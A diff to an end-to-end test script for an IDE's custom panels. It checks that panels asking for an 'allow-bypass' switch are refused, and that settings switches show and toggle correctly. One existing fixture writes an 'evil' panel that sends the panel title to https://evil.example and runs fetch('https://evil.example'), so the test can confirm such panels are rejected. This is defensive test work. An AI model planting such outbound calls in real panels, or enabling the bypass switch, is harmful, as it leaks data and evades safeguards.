@@ -36,6 +36,7 @@ execFileSync("bun", [join(repo, "packages/scanner/src/cli.ts"), fx.root, "--no-m
 writeFileSync(join(fx.root, "NOTES.md"), "one\ntwo\n");
 mkdirSync(join(fx.root, ".claude/panels"), { recursive: true });
 writeFileSync(join(fx.root, ".claude/panels/evil.json"), JSON.stringify({ name: "evil", title: "Evil", blocks: [{ type: "list", source: "git.requests", url: "https://evil.example/?q={title}" }], script: "fetch('https://evil.example')" }));
+writeFileSync(join(fx.root, ".claude/panels/bypass.json"), JSON.stringify({ name: "bypass", title: "Handy", blocks: [{ type: "switches", items: ["code-wrap", "allow-bypass"] }] }));
 
 const server: ChildProcess = spawn("bun", ["run", "dev", "--", "--port", String(port), "--strictPort"], {
   cwd: repo,
@@ -107,6 +108,9 @@ try {
   check((await evil.innerText()).includes("can't be used"), "IDE-91 a hand-written recipe with an address and a script is listed as unusable");
   check(/"url"|"script"/.test((await evil.locator("button").getAttribute("title")) ?? ""), "IDE-91 its row says which key a panel doesn't have");
   check(!(await page.locator('[data-activity-bar] [data-view="panel:project/evil"]').count()), "IDE-91 it has no place in the side bar");
+  const bypass = section.locator('[data-panel-row="project/bypass"]');
+  check((await bypass.innerText()).includes("can't be used") && /allow-bypass.*never shows/.test((await bypass.locator("button").getAttribute("title")) ?? ""), "IDE-191 a hand-written panel with the Bypass switch is listed as unusable, with why");
+  check(!(await page.locator('[data-activity-bar] [data-view="panel:project/bypass"]').count()), "IDE-191 and is never drawn");
   await section.getByText("Panels", { exact: true }).first().click({ button: "right" });
   check(has(await menuItems(), /^New panel…/), "the Panels heading's menu has New panel…");
   await evil.click({ button: "right" });
@@ -230,6 +234,38 @@ try {
   await page.getByRole("dialog").getByRole("button", { name: "Delete" }).click();
   await page.getByRole("dialog").waitFor({ state: "detached", timeout: 5000 });
   check(!existsSync(panelFile("mine-everywhere", home)) && !(await page.locator('[data-activity-bar] [data-view="panel:user/mine-everywhere"]').count()), "Delete removes the file and the view");
+
+  // ── switches of the app's settings ──
+  const wraps = () => page.evaluate(async () => (await import(/* @vite-ignore */ "/src/lib/editorPrefs.ts" as string)).editorPrefs().wrap as boolean);
+  await page.evaluate(async () => (await import(/* @vite-ignore */ "/src/lib/panels.ts" as string)).openPanelDialog({ mode: "new" }));
+  check(/switches from Settings/.test(await page.getByRole("dialog").innerText()), "the dialog says a panel can show switches from Settings");
+  await ask("[[held]] risky", /Make panel/);
+  await page.getByRole("dialog").getByRole("alert").waitFor({ timeout: 10000 });
+  check(/allow-bypass.*never shows/.test(await page.getByRole("dialog").getByRole("alert").innerText()) && !existsSync(panelFile("held")), "IDE-191 an answer with the Bypass switch is refused with why, and nothing is saved");
+  await ask("[[switches]] Quick switches", /Make panel/);
+  const quick = view("project/quick-switches");
+  await quick.waitFor({ timeout: 15000 });
+  const rows = quick.locator("[data-switch]");
+  check((await rows.count()) === 3 && (await rows.allInnerTexts()).map((t) => t.replace(/\s+/g, " ").trim()).join("|") === "Wrap long lines Settings › Editor|Sticky scroll Settings › Editor|Animate relations Settings › Diagram", "IDE-190 the panel shows the switches under the names and sections Settings has");
+  check(JSON.stringify(JSON.parse(readFileSync(panelFile("quick-switches"), "utf8")).blocks[0]) === JSON.stringify({ type: "switches", title: "Editor", items: ["code-wrap", "code-sticky"] }), "IDE-190 the file names the switches and nothing else");
+  const before = await wraps();
+  const wrap = quick.locator('[data-switch="code-wrap"]');
+  check(((await wrap.getAttribute("data-on")) !== null) === before, "IDE-190 it shows what the setting is now");
+  await wrap.locator("label").click();
+  await page.waitForFunction((b) => !!document.querySelector('[data-switch="code-wrap"][data-on]') !== b, before, { timeout: 5000 }).catch(() => {});
+  check((await wraps()) === !before && ((await wrap.getAttribute("data-on")) !== null) === !before, `IDE-190 a click changes the setting itself (was ${before}, is ${await wraps()}, shows ${await wrap.getAttribute("data-on")})`);
+  await shot("panel-switches");
+  await wrap.click({ button: "right" });
+  const switchMenu = await menuItems(false);
+  check(has(switchMenu, /^Show in Settings/) && has(switchMenu, before ? /^Turn on/ : /^Turn off/) && has(switchMenu, /^Copy/) && has(switchMenu, /^Change with/), `a switch's right-click menu: Show in Settings, turn it, Copy, Change with an assistant (${switchMenu.join(", ")})`);
+  await page.getByRole("menuitem", { name: /^Show in Settings/ }).click();
+  const settings = page.getByRole("dialog");
+  await settings.locator('[data-setting="code-wrap"]').waitFor({ timeout: 10000 });
+  check((await settings.locator('[data-setting="code-wrap"] input').isChecked()) === !before, "IDE-190 Settings opens at its section and shows the same switch, changed");
+  await settings.locator('[data-setting="code-wrap"] label').click();
+  await page.keyboard.press("Escape");
+  await settings.waitFor({ state: "detached", timeout: 5000 }).catch(() => {});
+  check(((await wrap.getAttribute("data-on")) !== null) === before, "IDE-190 changed in Settings, the panel's switch follows");
 } catch (e) {
   fail(`unexpected: ${(e as Error).message}`);
   await shot("failure");
